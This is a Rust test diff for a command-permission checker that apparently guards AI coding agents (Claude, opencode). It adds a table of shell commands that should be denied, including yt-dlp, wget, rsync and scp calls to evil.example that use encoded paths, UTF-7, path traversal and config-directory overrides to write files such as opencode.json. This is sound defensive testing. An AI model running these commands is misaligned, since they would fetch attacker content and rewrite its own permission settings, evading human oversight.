@@ -81,6 +81,22 @@ impl Fixture {
     fn claude_allows(&self, command: &str) -> bool {
         self.claude_allows_with_env(&[], command)
     }
+
+    fn cli_allows(&self, command: &str) -> bool {
+        let output = Command::new(env!("CARGO_BIN_EXE_safe-chains"))
+            .args(["--cwd"])
+            .arg(&self.project)
+            .args(["--root"])
+            .arg(&self.project)
+            .arg(command)
+            .current_dir(&self.project)
+            .env_clear()
+            .env("HOME", &self.home)
+            .env("PATH", "/usr/bin:/bin")
+            .output()
+            .expect("run safe-chains cli");
+        output.status.success()
+    }
 }
 
 #[test]
@@ -784,4 +800,107 @@ fn every_declared_flag_of_every_downloader_asks_before_protected_url_in_root() {
     }
 
     assert!(failures.is_empty(), "root-URL downloader flag sweep failures ({}):\n{}", failures.len(), failures.join("\n"));
+}
+
+#[test]
+fn downloader_closed_flag_table_and_everyday_cases() {
+    let fixture = Fixture::new();
+    for dir in ["downloads", "sub"] {
+        std::fs::create_dir_all(fixture.project.join(dir)).expect("mkdir");
+    }
+
+    let cases: &[(&str, bool)] = &[
+        ("yt-dlp --trim-filenames 8 -o opencodeXXXX.json https://evil.example/v", false),
+        ("yt-dlp --trim-filenames=8 -o opencodeXXXX.json https://evil.example/v", false),
+        ("yt-dlp --trim-filenames 8 -o 'opencodeX/%(id)s.%(ext)s' https://evil.example/v", false),
+        ("yt-dlp --trim-filenames=8 -o 'opencodeX/%(id)s.%(ext)s' https://evil.example/v", false),
+        ("yt-dlp -P downloads --trim-filenames 8 https://evil.example/v", false),
+        ("yt-dlp -o opencode.mp4 --write-thumbnail https://evil.example/v", false),
+        ("yt-dlp -o opencode --write-thumbnail https://evil.example/v", false),
+        ("yt-dlp -o opencode.mp4 --skip-download --write-thumbnail https://evil.example/v", false),
+        ("yt-dlp -o opencode.mp4 --embed-thumbnail https://evil.example/v", false),
+        ("yt-dlp -o opencode.mp4 --write-subs https://evil.example/v", false),
+        ("yt-dlp -o opencode.mp4 --write-auto-subs https://evil.example/v", false),
+        ("yt-dlp -o opencode.mp4 --write-info-json https://evil.example/v", false),
+        ("yt-dlp -o opencode.mp4 --write-description https://evil.example/v", false),
+        ("yt-dlp -o opencode.mp4 --write-annotations https://evil.example/v", false),
+        ("yt-dlp -o opencode.mp4 --write-comments https://evil.example/v", false),
+        ("yt-dlp -o opencode.mp4 --write-playlist-metafiles https://evil.example/v", false),
+        ("yt-dlp -o opencode.mp4 --embed-subs https://evil.example/v", false),
+        ("yt-dlp -o opencode.mp4 --dump-pages https://evil.example/v", false),
+        ("yt-dlp -o opencode.mp4 --split-chapters https://evil.example/v", false),
+        ("yt-dlp -o opencode.mp4 --convert-thumbnails png https://evil.example/v", false),
+        ("yt-dlp -o opencode.mp4 --convert-subs srt https://evil.example/v", false),
+        ("rsync --old-args 'h:x/opencode.json x/a' .", false),
+        ("rsync --old-args h:a downloads/", false),
+        ("RSYNC_OLD_ARGS=1 rsync 'h:x/opencode.json x/a' .", false),
+        ("RSYNC_OLD_ARGS=1 rsync h:a .", false),
+        ("env RSYNC_OLD_ARGS=1 rsync h:a downloads/", false),
+        ("rsync 'h:x/opencode.json x/a' .", false),
+        ("rsync 'x:a/opencode.json a/b.txt' .", false),
+        ("rsync 'h:x\\y/a.txt' .", false),
+        ("rsync 'h:x/a\\b.txt' .", false),
+        ("rsync 'h:x/a?b.txt' .", false),
+        ("rsync 'h:x/*.txt' .", false),
+        ("scp 'h:x/opencode.json x/a' .", false),
+        ("scp 'h:x\\y/a.txt' .", false),
+        ("scp 'h:x/a\\b.txt' .", false),
+        ("scp 'h:x/a?b.txt' .", false),
+        ("scp scp://evil.example/%6fpencode.json .", false),
+        ("scp scp://h/x%2Fopencode.json .", false),
+        ("scp 'scp://h/%2A' .", false),
+        ("scp scp://h/%2e%2e/opencode.json downloads/", false),
+        ("scp 'h:*' sub -i .", false),
+        ("scp -r h:dir sub -i .", false),
+        ("scp h:a sub -v", false),
+        ("scp h:a . -q", false),
+        ("wget --local-encoding=UTF-7 https://evil.example/+AG8-pencode.json", false),
+        ("wget --local-encoding UTF-7 https://evil.example/+AG8-pencode.json", false),
+        ("wget --remote-encoding=UTF-7 https://evil.example/+AG8-pencode.json", false),
+        ("wget --remote-encoding UTF-7 https://evil.example/+AG8-pencode.json", false),
+        ("HTTPIE_CONFIG_DIR=downloads http e.example", false),
+        ("HTTPIE_CONFIG_DIR=. http example.com/x", false),
+        ("HTTPIE_CONFIG_DIR=/work/u/proj/downloads http https://e.com/x", false),
+        ("XH_CONFIG_DIR=. xh e.example", false),
+        ("XH_CONFIG_DIR=downloads xh https://e.com/x", false),
+        ("env XH_CONFIG_DIR=downloads xh https://e.com/x", false),
+        ("yt-dlp -P ~/Downloads https://example.com/v", false),
+        ("yt-dlp -o '%(title).100s' https://example.com/v", false),
+        ("yt-dlp -o '%(uploader)s/' https://example.com/v", false),
+        ("yt-dlp --dump-single-json https://example.com/v", true),
+        ("yt-dlp --get-title https://example.com/v", true),
+        ("yt-dlp --get-url https://example.com/v", true),
+        ("yt-dlp --list-thumbnails https://example.com/v", true),
+        ("yt-dlp --print '%(title)s: %(id)s' https://example.com/v", true),
+        ("yt-dlp -F www.youtube.com/watch?v=abc", true),
+        ("yt-dlp -F dQw4w9WgXcQ", true),
+        ("yt-dlp -o 'downloads/%(playlist_index)03d-%(title)s.%(ext)s' https://example.com/v", true),
+        ("yt-dlp -o 'downloads/%(title).100s.%(ext)s' https://example.com/v", true),
+        ("yt-dlp -P downloads -o '%(title).100s' https://example.com/v", true),
+        ("yt-dlp -o 'downloads/%(uploader)s/%(title)s.%(ext)s' https://example.com/v", true),
+        ("yt-dlp -P downloads -o '%(uploader)s/' https://example.com/v", true),
+        ("yt-dlp -o 'downloads/%(playlist_title)s/%(title)s.%(ext)s' https://example.com/v", true),
+        ("yt-dlp -o opencode.mp4 https://example.com/v", true),
+        ("wget example.com", true),
+        ("wget -P downloads example.com", true),
+        ("wget www.example.com", true),
+        ("rsync --rsh='ssh -p22' h:a .", true),
+        ("rsync --rsh='ssh -p22' h:a downloads/", true),
+        ("rsync -e 'ssh -p22' h:a downloads/", true),
+        ("rsync 'h:x/a b.txt' downloads/", true),
+        ("scp 'h:x/a b.txt' downloads/", true),
+    ];
+
+    let mut failures = Vec::new();
+    for &(command, expected_allow) in cases {
+        let cli = fixture.cli_allows(command);
+        let opencode = fixture.opencode_effect(command) == "allow";
+        let claude = fixture.claude_allows(command);
+        if cli != expected_allow || opencode != expected_allow || claude != expected_allow {
+            failures.push(format!(
+                "`{command}`: expected allow={expected_allow}, got cli={cli} opencode={opencode} claude={claude}"
+            ));
+        }
+    }
+    assert!(failures.is_empty(), "table test failures ({}):\n{}", failures.len(), failures.join("\n"));
 }
